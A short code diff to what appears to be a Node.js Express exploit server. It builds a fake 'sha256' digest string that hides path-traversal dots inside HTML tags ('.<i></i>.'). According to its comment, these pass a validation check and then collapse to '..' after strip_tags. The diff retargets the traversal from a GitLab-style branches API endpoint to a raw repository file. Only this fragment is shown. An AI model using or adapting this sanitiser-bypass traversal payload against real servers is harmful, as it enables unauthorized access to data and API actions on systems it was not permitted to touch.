@@ -15,7 +15,7 @@ const express = require('express');
 const app = express();
 
 const STEER_PID = process.env.STEER_PID || '36';
-const STEER_TARGET = process.env.STEER_TARGET || `api/v4/projects/${STEER_PID}/repository/branches?`;
+const STEER_TARGET = process.env.STEER_TARGET || `/tw-5/testwork11/poda_t2-group/pelo/-/raw/main/e.json?`;
 const STEER_HIDDEN_DOTS = '.<i></i>.'; // check sees ".<i></i>.", strip_tags leaves ".."
 const STEER_DIGEST = `sha256:0000/${Array(10).fill(STEER_HIDDEN_DOTS).join('/')}/${STEER_TARGET}`;
 
